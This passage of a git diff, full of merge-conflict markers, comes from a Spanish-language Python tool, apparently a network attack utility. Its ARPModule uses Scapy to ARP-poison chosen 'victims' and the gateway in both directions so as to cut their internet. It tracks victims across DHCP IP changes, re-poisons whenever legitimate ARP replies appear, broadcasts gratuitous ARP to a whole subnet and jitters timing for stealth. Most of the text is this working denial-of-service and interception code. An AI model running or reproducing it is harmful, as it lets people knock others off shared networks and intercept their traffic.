-                    f"[ARP Multi] ciclo #{ciclo} → {len(ips_activos)} víctimas",
-                    "pkt"
-                )
-
-                # ── GARP periódico (más eficiente para multi-target) ──
-                if garp and ciclo % _GARP_CADA == 0:
-                    self._enviar_garp(gateway, mac_src, write_callback)
-
-                # ── Verificar efectividad (muestra aleatoria) ─────────
-                if ciclo % _VERIFICAR_CADA == 0 and ips_activos:
-                    muestra = random.choice(ips_activos)
-                    ok = self._verificar_efectividad(muestra[0])
-                    if ok:
-                        write_callback(
-                            f"  ✔ {muestra[0]} activa — internet cortado\n"
-                        )
-                    else:
-                        write_callback(
-                            f"  ⚠ {muestra[0]} no responde — ¿desconectada?\n"
-                        )
-
-                # Intervalo
-                if stealth:
-                    iv = random.uniform(interval_base * 0.6, interval_base * 1.8)
-                elif jitter:
-                    iv = interval_base + random.uniform(-0.5, 0.5)
-                else:
-                    iv = interval_base
-                time.sleep(max(0.5, iv))
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
 
         except Exception as e:
             write_callback(f"✗ Error: {e}\n")
             self.logger.log(f"[ARP Multi] Error: {e}", "err")
         finally:
-<<<<<<< HEAD
             _unregister_active_session(session_tracker)
             write_callback(f"⟳ Restaurando ARP de {len(targets)} víctima(s) + gateway...\n")
             for ip, info in targets.items():
@@ -2665,44 +2082,6 @@ class ARPModule:
 
         while not stop_event.is_set() and _estado["arp"].is_set():
             if stop_event.wait(timeout=intervalo) or not _estado["arp"].is_set():
-=======
-            # Restaurar ARP de todas las víctimas Y del gateway
-            write_callback(f"⟳ Restaurando ARP de {len(targets)} víctima(s) + gateway...\n")
-            for ip, info in targets.items():
-                self._restore_arp(ip, gateway, info["mac"], mac_gw_real, write_callback)
-            write_callback(f"✔ Todas las tablas ARP restauradas.\n")
-            # Restaurar IP forwarding
-            self._restore_ip_forwarding(write_callback)
-            stop_callback()
-
-    # ── Seguimiento dinámico ──────────────────────────────────────────
-    def _seguimiento_loop(self, estado, lock, gateway, mac_src, write_callback):
-        """Re-resuelve periódicamente el objetivo para seguirlo
-        aunque cambie de IP (DHCP / renovación de lease).
-
-        Usa un intervalo adaptativo:
-          - Rápido justo después de un cambio de IP (8s)
-          - Normal cuando está estable (20s)
-          - Lento cuando lleva mucho rato sin cambiar (45s)
-          - Reintentos frecuentes cuando está offline (10s)
-
-        Cuando detecta un cambio de IP, envía una RÁFAGA BIDIRECCIONAL
-        inmediata para cortar internet en la nueva IP sin esperar al
-        bucle principal.
-        """
-        try:
-            from scapy.all import Ether, ARP, sendp
-        except ImportError:
-            return
-
-        intervalo = _INTERVALO_NORMAL
-        ciclos_estable = 0       # Cuántos ciclos sin cambio
-        ciclos_offline = 0       # Cuántos ciclos offline consecutivos
-
-        while _estado["arp"].is_set():
-            time.sleep(intervalo)
-            if not _estado["arp"].is_set():
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
                 return
 
             with lock:
@@ -2713,38 +2092,19 @@ class ARPModule:
             ip_nueva = None
             metodo_detalle = ""
 
-<<<<<<< HEAD
-=======
-            # ── Búsqueda según el modo ────────────────────────────────
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
             if modo == "mac":
                 with lock:
                     mac_obj = estado["mac"]
 
-<<<<<<< HEAD
                 # Pipeline de 3 fases
-=======
-                # Pipeline de 3 fases para MAC
-                # Fase 1: caché ARP (instantáneo)
-                from modulos.discovery import _buscar_ip_por_mac_cache
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
                 ip_nueva = _buscar_ip_por_mac_cache(mac_obj)
                 if ip_nueva:
                     metodo_detalle = "caché ARP"
                 else:
-<<<<<<< HEAD
-=======
-                    # Fase 2: unicast a última IP conocida
-                    from modulos.discovery import _buscar_ip_por_mac_rapido
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
                     ip_nueva = _buscar_ip_por_mac_rapido(mac_obj, ip_actual)
                     if ip_nueva:
                         metodo_detalle = "unicast ARP"
                     else:
-<<<<<<< HEAD
-=======
-                        # Fase 3: scan completo L2
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
                         from modulos.discovery import _buscar_ip_por_mac as _buscar_full
                         ip_nueva, met = _buscar_full(mac_obj)
                         if ip_nueva:
@@ -2754,14 +2114,8 @@ class ARPModule:
                 ip_nueva, met = _resolver_hostname(estado["objetivo"])
                 metodo_detalle = met or ""
 
-<<<<<<< HEAD
             # Evaluar cambio de IP
             if ip_nueva and ip_nueva != ip_actual:
-=======
-            # ── Evaluar resultado ─────────────────────────────────────
-            if ip_nueva and ip_nueva != ip_actual:
-                # ¡El objetivo cambió de IP!
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
                 mac_nueva = _obtener_mac(ip_nueva) or estado["mac"]
                 fab = _fabricante_mac(mac_nueva)
                 with lock:
@@ -2772,7 +2126,6 @@ class ARPModule:
                     estado["cambios_ip"] += 1
                     estado["ultimo_cambio"] = time.time()
                     mac_gw = estado["mac_gw_real"]
-<<<<<<< HEAD
 
                 ciclos_estable = 0
                 ciclos_offline = 0
@@ -2806,59 +2159,11 @@ class ARPModule:
 
             elif ip_nueva and ip_nueva == ip_actual:
                 if not online:
-=======
-                ciclos_estable = 0
-                ciclos_offline = 0
-                intervalo = _INTERVALO_MIN  # Escanear rápido tras cambio
-                write_callback(
-                    f"⚠ IP cambió: {ip_actual} → {ip_nueva} "
-                    f"(vía {metodo_detalle})\n"
-                )
-                self.logger.log(
-                    f"[ARP] Objetivo re-localizado: {ip_actual} → {ip_nueva} "
-                    f"({metodo_detalle})", "warn"
-                )
-
-                # ── RÁFAGA BIDIRECCIONAL inmediata tras cambio de IP ──
-                # Cortar internet en la nueva IP ANTES de que el bucle
-                # principal envíe su siguiente paquete
-                write_callback(f"  ⚡ Ráfaga BIDIRECCIONAL → nueva IP {ip_nueva}\n")
-                for _ in range(10):
-                    # Envenenar víctima
-                    pkt_v = (Ether(src=mac_src, dst=mac_nueva) /
-                             ARP(pdst=ip_nueva, hwdst=mac_nueva,
-                                 psrc=gateway, hwsrc=mac_src, op=2))
-                    sendp(pkt_v, verbose=0)
-                    # Envenenar gateway
-                    if mac_gw:
-                        pkt_g = (Ether(src=mac_src, dst=mac_gw) /
-                                 ARP(pdst=gateway, hwdst=mac_gw,
-                                     psrc=ip_nueva, hwsrc=mac_src, op=2))
-                        sendp(pkt_g, verbose=0)
-                    time.sleep(0.03)
-                write_callback(f"  ✔ Internet cortado en {ip_nueva}\n")
-
-                # También envenenar la IP ANTIGUA en el gateway por si
-                # el gateway aún tiene la ruta cacheada
-                if mac_gw:
-                    for _ in range(3):
-                        pkt_old = (Ether(src=mac_src, dst=mac_gw) /
-                                   ARP(pdst=gateway, hwdst=mac_gw,
-                                       psrc=ip_actual, hwsrc=mac_src, op=2))
-                        sendp(pkt_old, verbose=0)
-                        time.sleep(0.03)
-
-            elif ip_nueva and ip_nueva == ip_actual:
-                # Sigue en la misma IP — estable
-                if not online:
-                    # Volvió a estar online
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
                     with lock:
                         estado["online"] = True
                         mac_act = estado["mac"]
                         mac_gw = estado["mac_gw_real"]
                     ciclos_offline = 0
-<<<<<<< HEAD
                     write_callback(f"✔ Objetivo de vuelta online en {ip_actual} (vía {metodo_detalle})\n")
                     self.logger.log(f"[ARP] Objetivo online: {ip_actual}", "ok")
 
@@ -2878,31 +2183,6 @@ class ARPModule:
                             time.sleep(0.18)
 
                 ciclos_estable += 1
-=======
-                    write_callback(
-                        f"✔ Objetivo de vuelta online en {ip_actual} "
-                        f"(vía {metodo_detalle})\n"
-                    )
-                    self.logger.log(
-                        f"[ARP] Objetivo online: {ip_actual}", "ok"
-                    )
-                    # Re-envenenar inmediatamente al volver online
-                    write_callback(f"  ⚡ Re-envenenando bidireccional...\n")
-                    for _ in range(8):
-                        pkt_v = (Ether(src=mac_src, dst=mac_act) /
-                                 ARP(pdst=ip_actual, hwdst=mac_act,
-                                     psrc=gateway, hwsrc=mac_src, op=2))
-                        sendp(pkt_v, verbose=0)
-                        if mac_gw:
-                            pkt_g = (Ether(src=mac_src, dst=mac_gw) /
-                                     ARP(pdst=gateway, hwdst=mac_gw,
-                                         psrc=ip_actual, hwsrc=mac_src, op=2))
-                            sendp(pkt_g, verbose=0)
-                        time.sleep(0.03)
-
-                ciclos_estable += 1
-                # Adaptar intervalo: más lento cuanto más estable
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
                 if ciclos_estable > 10:
                     intervalo = _INTERVALO_MAX
                 elif ciclos_estable > 3:
@@ -2911,7 +2191,6 @@ class ARPModule:
                     intervalo = _INTERVALO_MIN
 
             elif ip_nueva is None:
-<<<<<<< HEAD
                 ciclos_offline += 1
                 ciclos_estable = 0
                 intervalo = _INTERVALO_OFFLINE
@@ -2942,56 +2221,6 @@ class ARPModule:
                 if DHCP not in pkt or BOOTP not in pkt:
                     return
 
-=======
-                # Objetivo no visible
-                ciclos_offline += 1
-                ciclos_estable = 0
-                intervalo = _INTERVALO_OFFLINE  # Reintentar rápido
-
-                if ciclos_offline == 1:
-                    # Primera vez offline
-                    with lock:
-                        estado["online"] = False
-                    write_callback(
-                        f"⌛ Objetivo no visible (¿dormido/fuera de rango?)...\n"
-                    )
-                    self.logger.log(
-                        f"[ARP] Objetivo offline: {ip_actual}", "warn"
-                    )
-                elif ciclos_offline % 6 == 0:
-                    # Cada ~60s recordar que sigue offline
-                    mins = (ciclos_offline * _INTERVALO_OFFLINE) // 60
-                    write_callback(
-                        f"⌛ Objetivo offline ({mins}+ min). "
-                        f"Seguirá buscando...\n"
-                    )
-
-    # ── DHCP Sniffer pasivo ───────────────────────────────────────────
-    def _dhcp_watcher(self, estado, lock, gateway, mac_src, write_callback):
-        """Monitorea paquetes DHCP ACK para detectar cambios de IP
-        instantáneamente, sin necesidad de escanear la red.
-
-        Complementa al _seguimiento_loop: el sniffer detecta cambios
-        en tiempo real (~0ms), y el polling sirve como fallback.
-
-        Cuando detecta un cambio, envía una RÁFAGA BIDIRECCIONAL
-        inmediata para cortar internet en la nueva IP.
-        """
-        try:
-            from scapy.all import sniff, DHCP, IP, Ether, BOOTP, ARP, sendp
-        except ImportError:
-            return
-
-        def _procesar(pkt):
-            """Callback para cada paquete DHCP capturado."""
-            if not _estado["arp"].is_set():
-                return
-            try:
-                if DHCP not in pkt:
-                    return
-
-                # Buscar message-type en las opciones DHCP
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
                 msg_type = None
                 for opt in pkt[DHCP].options:
                     if isinstance(opt, tuple) and opt[0] == "message-type":
@@ -3001,24 +2230,12 @@ class ARPModule:
                 if msg_type != 5:  # Solo DHCP ACK
                     return
 
-<<<<<<< HEAD
                 mac_raw = pkt[BOOTP].chaddr[:6]
                 mac_cliente = ":".join(f"{b:02x}" for b in mac_raw).lower()
-=======
-                # Extraer MAC del cliente desde BOOTP
-                if BOOTP in pkt:
-                    mac_raw = pkt[BOOTP].chaddr[:6]
-                    mac_cliente = ":".join(f"{b:02x}" for b in mac_raw)
-                else:
-                    return
-
-                # Extraer IP asignada (yiaddr = your IP address)
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
                 ip_asignada = pkt[BOOTP].yiaddr
                 if not ip_asignada or ip_asignada == "0.0.0.0":
                     return
 
-<<<<<<< HEAD
                 with lock:
                     mac_objetivo = (_normalizar_mac(estado.get("mac")) or "").lower()
                     ip_actual = estado.get("ip")
@@ -3076,358 +2293,18 @@ class ARPModule:
 
     def _verificar_efectividad_unicast(self, ip_victima, mac_victima, active_iface=None):
         """Comprueba si la víctima sigue activa usando unicast directo."""
-=======
-                mac_norm = _normalizar_mac(mac_cliente)
-                with lock:
-                    mac_objetivo = _normalizar_mac(estado["mac"])
-                    ip_actual = estado["ip"]
-                    mac_gw = estado["mac_gw_real"]
-
-                if mac_norm == mac_objetivo:
-                    if ip_asignada != ip_actual:
-                        # ¡El objetivo recibió una IP nueva!
-                        mac_nueva = _obtener_mac(ip_asignada) or mac_cliente
-                        fab = _fabricante_mac(mac_nueva)
-                        with lock:
-                            old_ip = estado["ip"]
-                            estado["ip"] = ip_asignada
-                            estado["mac"] = mac_nueva
-                            estado["fabricante"] = fab
-                            estado["online"] = True
-                            estado["cambios_ip"] += 1
-                            estado["ultimo_cambio"] = time.time()
-                        write_callback(
-                            f"⚡ DHCP detectó cambio: {old_ip} → {ip_asignada} "
-                            f"(instantáneo)\n"
-                        )
-                        self.logger.log(
-                            f"[ARP] DHCP ACK: {old_ip} → {ip_asignada}", "warn"
-                        )
-
-                        # RÁFAGA BIDIRECCIONAL inmediata
-                        write_callback(f"  ⚡ Cortando internet en {ip_asignada}...\n")
-                        for _ in range(10):
-                            pkt_v = (Ether(src=mac_src, dst=mac_nueva) /
-                                     ARP(pdst=ip_asignada, hwdst=mac_nueva,
-                                         psrc=gateway, hwsrc=mac_src, op=2))
-                            sendp(pkt_v, verbose=0)
-                            if mac_gw:
-                                pkt_g = (Ether(src=mac_src, dst=mac_gw) /
-                                         ARP(pdst=gateway, hwdst=mac_gw,
-                                             psrc=ip_asignada, hwsrc=mac_src, op=2))
-                                sendp(pkt_g, verbose=0)
-                            time.sleep(0.03)
-
-                        # Envenenar IP antigua en el gateway
-                        if mac_gw:
-                            for _ in range(3):
-                                pkt_old = (Ether(src=mac_src, dst=mac_gw) /
-                                           ARP(pdst=gateway, hwdst=mac_gw,
-                                               psrc=old_ip, hwsrc=mac_src, op=2))
-                                sendp(pkt_old, verbose=0)
-
-                        write_callback(f"  ✔ Internet cortado en nueva IP\n")
-
-                    else:
-                        # Misma IP: DHCP ACK de renovación sin cambio.
-                        # Aún así, re-envenenar por si la renovación
-                        # hizo que la víctima verificara su gateway
-                        mac_act = mac_norm
-                        for _ in range(5):
-                            pkt_v = (Ether(src=mac_src, dst=mac_act) /
-                                     ARP(pdst=ip_asignada, hwdst=mac_act,
-                                         psrc=gateway, hwsrc=mac_src, op=2))
-                            sendp(pkt_v, verbose=0)
-                            if mac_gw:
-                                pkt_g = (Ether(src=mac_src, dst=mac_gw) /
-                                         ARP(pdst=gateway, hwdst=mac_gw,
-                                             psrc=ip_asignada, hwsrc=mac_src, op=2))
-                                sendp(pkt_g, verbose=0)
-                            time.sleep(0.03)
-
-            except Exception:
-                pass  # No romper el sniffer por errores puntuales
-
-        try:
-            sniff(
-                filter="udp and (port 67 or port 68)",
-                prn=_procesar,
-                stop_filter=lambda _: not _estado["arp"].is_set(),
-                store=False
-            )
-        except Exception:
-            pass  # Si el sniffer DHCP falla, el polling sigue funcionando
-
-    # ── Monitor reactivo BIDIRECCIONAL ────────────────────────────────
-    def _arp_monitor(self, estado, lock, gateway, mac_src, write_callback):
-        """Monitorea tráfico ARP y re-envenena inmediatamente si:
-          1. La víctima pregunta por el gateway (who-has, op=1)
-          2. El gateway real responde con su MAC legítima (is-at, op=2)
-             → La víctima restauraría su caché, hay que re-envenenar.
-          3. El gateway pregunta por la víctima (who-has, op=1)
-             → Re-envenenar gateway para que no localice a la víctima.
-          4. La víctima responde al gateway con su MAC real
-             → Re-envenenar gateway para sobrescribir la respuesta.
-
-        BIDIRECCIONAL: se re-envenena SIEMPRE en ambas direcciones
-        para mantener el corte total de internet.
-        """
-        try:
-            from scapy.all import ARP, Ether, sniff, sendp
-        except ImportError:
-            return
-
-        def _construir_pkt_victima(ip_dst, mac_dst):
-            return (Ether(src=mac_src, dst=mac_dst) /
-                    ARP(pdst=ip_dst, hwdst=mac_dst,
-                        psrc=gateway, hwsrc=mac_src, op=2))
-
-        def _construir_pkt_gateway(ip_victima, mac_gw):
-            if not mac_gw:
-                return None
-            return (Ether(src=mac_src, dst=mac_gw) /
-                    ARP(pdst=gateway, hwdst=mac_gw,
-                        psrc=ip_victima, hwsrc=mac_src, op=2))
-
-        def _react(p):
-            if not _estado["arp"].is_set():
-                return
-            if ARP not in p:
-                return
-
-            with lock:
-                ip_act, mac_act = estado["ip"], estado["mac"]
-                mac_gw = estado.get("mac_gw_real")
-
-            # ── Caso 1: la víctima pregunta "¿quién es el gateway?" ──
-            # Respondemos inmediatamente con nuestra MAC falsa
-            # Y también re-envenenamos al gateway
-            if p[ARP].op == 1:  # who-has
-                if p[ARP].psrc == ip_act and p[ARP].pdst == gateway:
-                    # Envenenar víctima (respuesta rápida)
-                    sendp(_construir_pkt_victima(ip_act, mac_act),
-                          verbose=0, count=5)
-                    # Envenenar gateway también
-                    pkt_gw = _construir_pkt_gateway(ip_act, mac_gw)
-                    if pkt_gw:
-                        sendp(pkt_gw, verbose=0, count=3)
-
-                # ── Caso 3: el gateway pregunta por la víctima ────────
-                # Re-envenenar gateway para que no localice la víctima
-                elif p[ARP].psrc == gateway and p[ARP].pdst == ip_act:
-                    pkt_gw = _construir_pkt_gateway(ip_act, mac_gw)
-                    if pkt_gw:
-                        sendp(pkt_gw, verbose=0, count=5)
-                    # También re-envenenar víctima
-                    sendp(_construir_pkt_victima(ip_act, mac_act),
-                          verbose=0, count=3)
-
-            # ── Caso 2: el gateway real responde con su MAC legítima ─
-            # Esto sobrescribiría nuestro envenenamiento → re-envenenar
-            elif p[ARP].op == 2:  # is-at
-                if p[ARP].psrc == gateway and mac_gw:
-                    # El gateway está respondiendo con su MAC real
-                    if p[ARP].hwsrc == mac_gw:
-                        # Si va dirigido a la víctima o es broadcast
-                        dst = p[Ether].dst if Ether in p else ""
-                        if dst == mac_act or dst == "ff:ff:ff:ff:ff:ff":
-                            # Re-envenenar AMBAS direcciones
-                            sendp(_construir_pkt_victima(ip_act, mac_act),
-                                  verbose=0, count=5)
-                            pkt_gw = _construir_pkt_gateway(ip_act, mac_gw)
-                            if pkt_gw:
-                                sendp(pkt_gw, verbose=0, count=3)
-
-                # ── Caso 4: la víctima responde con su MAC real ──────
-                # El gateway recuperaría la ruta real → re-envenenar
-                elif p[ARP].psrc == ip_act:
-                    if p[ARP].hwsrc == mac_act:
-                        dst = p[Ether].dst if Ether in p else ""
-                        if dst == mac_gw or dst == "ff:ff:ff:ff:ff:ff":
-                            # Re-envenenar gateway
-                            pkt_gw = _construir_pkt_gateway(ip_act, mac_gw)
-                            if pkt_gw:
-                                sendp(pkt_gw, verbose=0, count=5)
-                            # También re-envenenar víctima
-                            sendp(_construir_pkt_victima(ip_act, mac_act),
-                                  verbose=0, count=3)
-
-        sniff(filter="arp", prn=_react,
-              stop_filter=lambda _: not _estado["arp"].is_set(), store=False)
-
-    # ── Monitor reactivo multi-target BIDIRECCIONAL ───────────────────
-    def _arp_monitor_multi(self, targets, lock, gateway, mac_src,
-                           mac_gw_real, write_callback):
-        """Monitor reactivo BIDIRECCIONAL para ataque multi-target.
-        Vigila si CUALQUIER víctima pregunta por el gateway, si el
-        gateway pregunta por alguna víctima, y si alguno responde
-        con su MAC real → re-envenena de inmediato en ambas direcciones.
-        """
-        try:
-            from scapy.all import ARP, Ether, sniff, sendp
-        except ImportError:
-            return
-
-        def _react(p):
-            if not _estado["arp"].is_set():
-                return
-            if ARP not in p:
-                return
-
-            # ── Caso 1: alguna víctima pregunta por el gateway ────────
-            if p[ARP].op == 1:  # who-has
-                src_ip = p[ARP].psrc
-                dst_ip = p[ARP].pdst
-
-                if dst_ip == gateway:
-                    with lock:
-                        if src_ip in targets:
-                            info = targets[src_ip]
-                            # Envenenar víctima
-                            pkt_v = (Ether(src=mac_src, dst=info["mac"]) /
-                                     ARP(pdst=src_ip, hwdst=info["mac"],
-                                         psrc=gateway, hwsrc=mac_src, op=2))
-                            sendp(pkt_v, verbose=0, count=5)
-                            # Envenenar gateway
-                            if mac_gw_real:
-                                pkt_g = (Ether(src=mac_src, dst=mac_gw_real) /
-                                         ARP(pdst=gateway, hwdst=mac_gw_real,
-                                             psrc=src_ip, hwsrc=mac_src, op=2))
-                                sendp(pkt_g, verbose=0, count=3)
-
-                # El gateway pregunta por alguna víctima
-                elif src_ip == gateway:
-                    with lock:
-                        if dst_ip in targets:
-                            info = targets[dst_ip]
-                            # Envenenar gateway
-                            if mac_gw_real:
-                                pkt_g = (Ether(src=mac_src, dst=mac_gw_real) /
-                                         ARP(pdst=gateway, hwdst=mac_gw_real,
-                                             psrc=dst_ip, hwsrc=mac_src, op=2))
-                                sendp(pkt_g, verbose=0, count=5)
-                            # Envenenar víctima
-                            pkt_v = (Ether(src=mac_src, dst=info["mac"]) /
-                                     ARP(pdst=dst_ip, hwdst=info["mac"],
-                                         psrc=gateway, hwsrc=mac_src, op=2))
-                            sendp(pkt_v, verbose=0, count=3)
-
-            # ── Caso 2: gateway responde con su MAC real ──────────────
-            elif p[ARP].op == 2 and mac_gw_real:  # is-at
-                if p[ARP].psrc == gateway and p[ARP].hwsrc == mac_gw_real:
-                    dst = p[Ether].dst if Ether in p else ""
-                    with lock:
-                        if dst == "ff:ff:ff:ff:ff:ff":
-                            # Broadcast: re-envenenar TODAS bidireccional
-                            for ip, info in targets.items():
-                                pkt_v = (Ether(src=mac_src, dst=info["mac"]) /
-                                         ARP(pdst=ip, hwdst=info["mac"],
-                                             psrc=gateway, hwsrc=mac_src, op=2))
-                                sendp(pkt_v, verbose=0, count=3)
-                                pkt_g = (Ether(src=mac_src, dst=mac_gw_real) /
-                                         ARP(pdst=gateway, hwdst=mac_gw_real,
-                                             psrc=ip, hwsrc=mac_src, op=2))
-                                sendp(pkt_g, verbose=0, count=2)
-                        else:
-                            # Unicast: buscar la víctima destino
-                            for ip, info in targets.items():
-                                if info["mac"] == dst:
-                                    pkt_v = (Ether(src=mac_src, dst=dst) /
-                                             ARP(pdst=ip, hwdst=dst,
-                                                 psrc=gateway, hwsrc=mac_src,
-                                                 op=2))
-                                    sendp(pkt_v, verbose=0, count=5)
-                                    pkt_g = (Ether(src=mac_src, dst=mac_gw_real) /
-                                             ARP(pdst=gateway, hwdst=mac_gw_real,
-                                                 psrc=ip, hwsrc=mac_src, op=2))
-                                    sendp(pkt_g, verbose=0, count=3)
-                                    break
-
-                # Alguna víctima responde con su MAC real al gateway
-                else:
-                    src_ip = p[ARP].psrc
-                    with lock:
-                        if src_ip in targets:
-                            info = targets[src_ip]
-                            dst = p[Ether].dst if Ether in p else ""
-                            if dst == mac_gw_real or dst == "ff:ff:ff:ff:ff:ff":
-                                # Re-envenenar gateway
-                                if mac_gw_real:
-                                    pkt_g = (Ether(src=mac_src, dst=mac_gw_real) /
-                                             ARP(pdst=gateway, hwdst=mac_gw_real,
-                                                 psrc=src_ip, hwsrc=mac_src, op=2))
-                                    sendp(pkt_g, verbose=0, count=5)
-                                # Re-envenenar víctima
-                                pkt_v = (Ether(src=mac_src, dst=info["mac"]) /
-                                         ARP(pdst=src_ip, hwdst=info["mac"],
-                                             psrc=gateway, hwsrc=mac_src, op=2))
-                                sendp(pkt_v, verbose=0, count=3)
-
-        sniff(filter="arp", prn=_react,
-              stop_filter=lambda _: not _estado["arp"].is_set(), store=False)
-
-    # ── Gratuitous ARP ────────────────────────────────────────────────
-    def _enviar_garp(self, ip_gateway, mac_src, write_callback):
-        """Envía un Gratuitous ARP broadcast.
-
-        Dice a TODA la subred: "El gateway ({ip_gateway}) está en
-        {mac_src}". Envenena todos los hosts de un golpe.
-        Más ruidoso que unicast, pero más eficiente para multi-target.
-        """
-        try:
-            from scapy.all import Ether, ARP, sendp
-        except ImportError:
-            return
-        pkt = (Ether(src=mac_src, dst="ff:ff:ff:ff:ff:ff") /
-               ARP(op=2,
-                   psrc=ip_gateway,
-                   hwsrc=mac_src,
-                   pdst=ip_gateway,
-                   hwdst="ff:ff:ff:ff:ff:ff"))
-        sendp(pkt, verbose=0)
-        write_callback("  📡 GARP broadcast → toda la subred\n")
-
-    # ── Verificación de efectividad ───────────────────────────────────
-    def _verificar_efectividad(self, ip_victima):
-        """Comprueba si la víctima sigue activa en la red (broadcast).
-
-        Envía un ARP request broadcast a la víctima. Si responde, el
-        dispositivo sigue en la red. Usado en multi-target donde no
-        conocemos la MAC actualizada de cada víctima.
-        """
-        try:
-            mac = _obtener_mac(ip_victima, intentos=1)
-            return mac is not None
-        except Exception:
-            return False
-
-    def _verificar_efectividad_unicast(self, ip_victima, mac_victima):
-        """Comprueba si la víctima sigue activa usando unicast directo.
-
-        A diferencia de _verificar_efectividad (broadcast), esta versión
-        envía el ARP request directamente a la MAC de la víctima en vez
-        de a ff:ff:ff:ff:ff:ff. Esto evita que el gateway vea la
-        petición y responda con su MAC real, lo cual podría deshacer
-        parcialmente el envenenamiento.
-        """
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
         try:
             from scapy.all import Ether, ARP, srp
             pkt = (Ether(dst=mac_victima) /
                    ARP(pdst=ip_victima, op=1))
-<<<<<<< HEAD
             kwargs = {"timeout": 1.2, "verbose": 0, "retry": 0}
             if active_iface:
                 kwargs["iface"] = active_iface
             ans, _ = srp(pkt, **kwargs)
-=======
-            ans, _ = srp(pkt, timeout=1.5, verbose=0, retry=0)
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
             return len(ans) > 0
         except Exception:
             return False
 
-<<<<<<< HEAD
     def _restore_arp(self, ip_target, gateway, mac_obj, mac_gw_real, active_iface=None, write_callback=None):
         """Restaura la tabla ARP de la víctima Y del gateway al valor legítimo con Burst Smoothing."""
         try:
@@ -3463,35 +2340,4 @@ class ARPModule:
         else:
             if write_callback:
                 write_callback("⚠ Restauración parcial (no se resolvió MAC de gateway).\n")
-=======
-    # ── Restauración ARP BIDIRECCIONAL ────────────────────────────────
-    def _restore_arp(self, ip_target, gateway, mac_obj, mac_gw_real, write_callback):
-        """Restaura la tabla ARP de la víctima Y del gateway al valor legítimo."""
-        try:
-            from scapy.all import Ether, ARP, sendp
-        except ImportError:
-            return
-
-        write_callback("⟳ Restaurando ARP...\n")
-
-        # Obtener la MAC real del gateway (si no la tenemos ya)
-        mac_gw = mac_gw_real or _obtener_mac(gateway)
-        if mac_obj and mac_gw:
-            # Restaurar víctima: "El gateway está en su MAC real"
-            rest_v = (Ether(src=mac_gw, dst=mac_obj) /
-                      ARP(pdst=ip_target, hwdst=mac_obj,
-                          psrc=gateway, hwsrc=mac_gw, op=2))
-
-            # Restaurar gateway: "La víctima está en su MAC real"
-            rest_g = (Ether(src=mac_obj, dst=mac_gw) /
-                      ARP(pdst=gateway, hwdst=mac_gw,
-                          psrc=ip_target, hwsrc=mac_obj, op=2))
-
-            sendp(rest_v, count=8, verbose=0)
-            sendp(rest_g, count=8, verbose=0)
-            write_callback("✔ Tablas ARP restauradas (víctima + gateway).\n")
-            self.logger.log("[ARP] Tablas ARP restauradas (bidireccional).", "ok")
-        else:
-            write_callback("⚠ Restauración parcial (no se pudo resolver MAC del gateway).\n")
->>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
             self.logger.log("[ARP] Restauración parcial.", "warn")
